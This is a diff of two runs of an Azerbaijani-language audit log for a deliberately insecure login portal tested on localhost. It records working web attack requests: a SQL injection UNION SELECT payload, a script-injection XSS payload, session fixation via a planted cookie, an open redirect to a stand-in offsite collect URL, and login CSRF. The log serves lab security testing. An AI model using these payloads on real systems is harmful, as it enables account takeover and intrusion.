@@ -1,12 +1,12 @@
 NVPL Login Audit -- INSECURE build yoxlamasi
-Tarix: 2026-12-16 21:47:37 +0400
+Tarix: 2026-12-17 17:50:26 +0400
 Hedef dairesi: yalniz 127.0.0.1 / localhost (lokal lab)
 
 --------------------------------------------------------------------------
 V1  SQL Injection (POST /portal/login, handle)
 --------------------------------------------------------------------------
 > POST /portal/login HTTP/1.1
-> Host: 127.0.0.1:50609
+> Host: 127.0.0.1:49670
 > Content-Type: application/x-www-form-urlencoded
 >
 > handle=o%27&passphrase=whatever
@@ -14,7 +14,7 @@ V1  SQL Injection (POST /portal/login, handle)
 < [panel bildirishi] Daxili sorgu xetasi: unrecognized token: &#34;&#39;o&#39;&#39;&#34;
 [KECHDI] Tek dirnaq daxili sorgu xetasi yaradir
 > POST /portal/login HTTP/1.1
-> Host: 127.0.0.1:50609
+> Host: 127.0.0.1:49670
 > Content-Type: application/x-www-form-urlencoded
 >
 > handle=nobody%27+UNION+SELECT+%27coordinator%27%2C%2711f6ad8ec52a2984abaafd7c3b516503785c2072%27%2C%27coordinator%27+--+&passphrase=x
@@ -37,7 +37,7 @@ V2  Duzsuz SHA-1 ile passphrase saxlanmasi
 V3  Cehd meheduyyeti yoxdur (olchulmush suretle)
 --------------------------------------------------------------------------
 Ardicil 25 sehv cehdin statuslari: [401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401, 401]
-Olchu: 25 cehd 0.044 saniyede getdi (~565 cehd/san, tam suretle, hech bir gecikme yoxdur)
+Olchu: 25 cehd 0.035 saniyede getdi (~705 cehd/san, tam suretle, hech bir gecikme yoxdur)
 [KECHDI] 25 ardicil sehv cehdden sonra belə gecikme/bloklama yoxdur
 
 --------------------------------------------------------------------------
@@ -50,26 +50,26 @@ Movcud handle, sehv passphrase -> 'Passphrase sehvdir'
 --------------------------------------------------------------------------
 V4b  Melumat ucun: cavab vaxti ile de hesab movcudlugu sizir
 --------------------------------------------------------------------------
-Orta cavab vaxti -- mevcud olmayan hesab: 1.4 ms, mevcud hesab: 1.4 ms
+Orta cavab vaxti -- mevcud olmayan hesab: 1.8 ms, mevcud hesab: 1.4 ms
 (Bu yalniz melumat ucundur -- V4-un esas subutu mesaj ferqidir, hech bir assert yoxdur, cunki vaxt ferqi ishe/maskine gore deyishe biler.)
 
 --------------------------------------------------------------------------
 V5  Reflected XSS ('attempted' echo-su)
 --------------------------------------------------------------------------
 > POST /portal/login HTTP/1.1
-> Host: 127.0.0.1:50609
+> Host: 127.0.0.1:49670
 > Content-Type: application/x-www-form-urlencoded
 >
-> handle=%3Cscript%3Ealert%28%27nvpl-xss-poc%27%29%3C%2Fscript%3E&passphrase=whatever-wrong
-< HTTP/1.1 500
-< [panel bildirishi] Daxili sorgu xetasi: near &#34;nvpl&#34;: syntax error
+> handle=%3Cscript%3Ealert%28%22nvpl-xss-poc%22%29%3C%2Fscript%3E&passphrase=whatever-wrong
+< HTTP/1.1 401
+< [panel bildirishi] Bele bir intern hesabi tapilmadi
 [KECHDI] Cavab govdesinde payload ESCAPE OLUNMAMISH (ICRA oluna bilen) shekilde var
 
 --------------------------------------------------------------------------
 V6  Zeif sessiya idaresi
 --------------------------------------------------------------------------
 > POST /portal/login HTTP/1.1
-> Host: 127.0.0.1:50609
+> Host: 127.0.0.1:49670
 > Content-Type: application/x-www-form-urlencoded
 > Cookie: portal_sid=offsite-planted-session-id
 >
@@ -85,7 +85,7 @@ V6  Zeif sessiya idaresi
 V7  Achiq yonlendirme ('next' parametri)
 --------------------------------------------------------------------------
 > POST /portal/login HTTP/1.1
-> Host: 127.0.0.1:50609
+> Host: 127.0.0.1:49670
 > Content-Type: application/x-www-form-urlencoded
 >
 > handle=coordinator&passphrase=Coord-2024%21&next=https%3A%2F%2Fexample-offsite.invalid%2Fcollect%3Ffrom%3Dintern-portal
@@ -98,7 +98,7 @@ V7  Achiq yonlendirme ('next' parametri)
 V8  Login CSRF (Origin basligi yoxlanilmir)
 --------------------------------------------------------------------------
 > POST /portal/login HTTP/1.1
-> Host: 127.0.0.1:50609
+> Host: 127.0.0.1:49670
 > Origin: https://example-offsite.invalid
 > Content-Type: application/x-www-form-urlencoded
 >
@@ -112,7 +112,7 @@ V8  Login CSRF (Origin basligi yoxlanilmir)
 V9  Tehlukesizlik header-lerinin chatishmazligi
 --------------------------------------------------------------------------
 > GET /portal/login HTTP/1.1
-> Host: 127.0.0.1:50609
+> Host: 127.0.0.1:49670
 < HTTP/1.1 200
 Chatishmayan basliqlar: ['X-Frame-Options', 'Content-Security-Policy', 'X-Content-Type-Options', 'Cache-Control']
 [KECHDI] X-Frame-Options, CSP, X-Content-Type-Options, Cache-Control heç biri yoxdur
